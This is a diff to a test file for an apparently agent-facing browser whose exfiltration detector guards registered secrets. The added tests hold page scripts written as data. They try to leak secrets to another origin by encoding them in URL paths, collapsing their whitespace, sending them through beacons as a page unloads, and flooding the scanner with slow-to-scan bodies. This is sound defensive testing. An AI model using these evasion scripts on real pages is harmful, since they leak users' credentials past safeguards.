@@ -69,6 +69,8 @@ const secrets = {
   mixed: "a%b/c&d99",
   percent: "100%25",
   spaces: "%20%20",
+  quoted: 'pa"ss-w0rd',
+  gaps: "two  gaps\nhere8",
 };
 const js = JSON.stringify;
 /** A header can only carry bytes, so script writes other text as UTF-8 bytes. */
@@ -118,6 +120,24 @@ const leaks: Array<[name: string, secret: keyof typeof secrets, script: string]>
   ["line break in a form", "lines", submit(secrets.lines, "utf-8")],
   ["line break in a URL", "lines", `fetch(to + "?d=" + ${js(secrets.lines)})`],
   ["base64 of encodeURI", "mixed", post(`btoa(encodeURI(${js(secrets.mixed)}))`)],
+  ["JSON in a URL's path", "quoted", `fetch(to + "/" + JSON.stringify({ p: ${js(secrets.quoted)} }))`],
+  [
+    "JSON with a line break in a URL's path",
+    "lines",
+    `fetch(to + "/" + JSON.stringify(${js(secrets.lines)}))`,
+  ],
+  [
+    "spaces a page collapsed while the line break stayed",
+    "gaps",
+    `(() => {
+      const shown = document.body.appendChild(document.createElement("pre"));
+      shown.style.whiteSpace = "pre-line";
+      shown.textContent = ${js(secrets.gaps)};
+      const body = shown.innerText;
+      shown.remove();
+      return fetch(to, { method: "POST", body });
+    })()`,
+  ],
 ];
 const honest: string[] = [
   post(js("width:100%")),
@@ -127,6 +147,21 @@ const honest: string[] = [
   header(js("\u00e9t\u00e9 \u00ff")),
   post(`JSON.stringify({ text: 'say "hi"\\n', css: "width:100%", path: "C:\\\\other" })`),
   submit("naïve 50% off", "windows-1252"),
+  // Bytes of an image that is one shade of gray: to a scanner, escapes that never end.
+  post("new Uint8Array(2_000_000).fill(37)"),
+  post("new Uint8Array(2_000_000).fill(92)"),
+  // Ends as one of the secrets does.
+  header(js("w/pass1 \u00e9")),
+];
+/** Requests a page makes while it is left, of which Chrome reports less. */
+const parting: Array<[script: string, arrives: boolean]> = [
+  ['navigator.sendBeacon(to, "x")', true],
+  [`navigator.sendBeacon(to, new Blob(["{}"], { type: "application/json" }))`, true],
+  ['fetch(to, { method: "POST", body: "b", keepalive: true })', true],
+  ['fetch(to, { method: "POST", body: "b", keepalive: true, headers: { "x-d": "key-1" } })', true],
+  ['fetch(to, { keepalive: true, headers: { "x-d": "\\u00e9t\\u00e9" } })', true],
+  [`navigator.sendBeacon(to, ${js(secrets.slash)})`, false],
+  [`fetch(to, { keepalive: true, headers: { accept: ${js("\u00e9new/pass1")} } })`, false],
 ];
 
 /** Two of these are the site a secret belongs to and another one that is allowed. */
@@ -143,7 +178,7 @@ function pages(scheme: string) {
       res.writeHead(200, {
         "content-type": "text/html",
         "access-control-allow-origin": req.headers.origin ?? "*",
-        "access-control-allow-headers": "x-d",
+        "access-control-allow-headers": "x-d, content-type",
         "access-control-allow-credentials": "true",
       });
       res.end("<!doctype html><title>page</title>");
@@ -197,6 +232,41 @@ describe.each(["http", "https"])("a page's requests to another allowed site over
     }
   }, 90_000);
 
+  test("what a page sends as it is left gets there too, without a secret", async () => {
+    const { received, start } = pages(scheme);
+    const [home, other] = [await start(), await start()];
+    const events: ExfilAttemptEvent[] = [];
+    const browser = createBrowser({
+      warmPoolSize: 0,
+      caBundlePem: readFileSync(file("ca.pem"), "utf8"),
+      onExfilAttempt: (event) => events.push(event),
+    });
+    try {
+      browser.registerSecret("slash", secrets.slash, { allowedOrigins: [home.origin] });
+      const session = await browser.open({ allow: [home.origin, other.origin] });
+      for (const event of ["pagehide", "visibilitychange"])
+        for (const [script, arrives] of parting) {
+          await session.goto(`${home.origin}/`);
+          const leaving = `addEventListener(${js(event)}, () => { ${script}; }, { once: true, capture: true })`;
+          const fn = `() => { const to = ${js(`${other.origin}/other`)}; ${leaving}; }`;
+          await session.act({ op: "eval", fn });
+          [received.length, events.length] = [0, 0];
+          await session.goto(`${home.origin}/next`);
+          for (let i = 0; i < 100 && received.length + events.length === 0; i++) await Bun.sleep(20);
+          expect([event, script, received.length, events.length]).toEqual([
+            event,
+            script,
+            arrives ? 1 : 0,
+            arrives ? 0 : 1,
+          ]);
+        }
+    } finally {
+      await browser.close();
+      home.server.close();
+      other.server.close();
+    }
+  }, 90_000);
+
   test("a page that sends bodies made to be slow to scan keeps nobody else waiting", async () => {
     const { start } = pages(scheme);
     const [home, other] = [await start(), await start()];
@@ -210,9 +280,10 @@ describe.each(["http", "https"])("a page's requests to another allowed site over
     try {
       for (let i = 0; i < 10; i++)
         browser.registerSecret(`k${i}`, `\\\\srv\\share${i}`, { allowedOrigins: [home.origin] });
+      browser.registerSecret("zeros", `${"0".repeat(4_096)}1`, { allowedOrigins: [home.origin] });
       const session = await browser.open({ allow: [home.origin, other.origin] });
       await session.goto(`${home.origin}/`);
-      for (const part of ["\\u005c", "\\u005cx", "\\\\srv\\shar%5c"]) {
+      for (const part of ["\\u005c", "\\u005cx", "\\\\srv\\shar%5c", "0"]) {
         const send = `fetch(${js(`${other.origin}/other`)}, { method: "POST", body: ${js(part)}.repeat(${Math.ceil(6_000_000 / part.length)}) })`;
         longest = 0;
         await session.act({ op: "eval", fn: `() => ${send}.then(() => 1, () => 1)` });
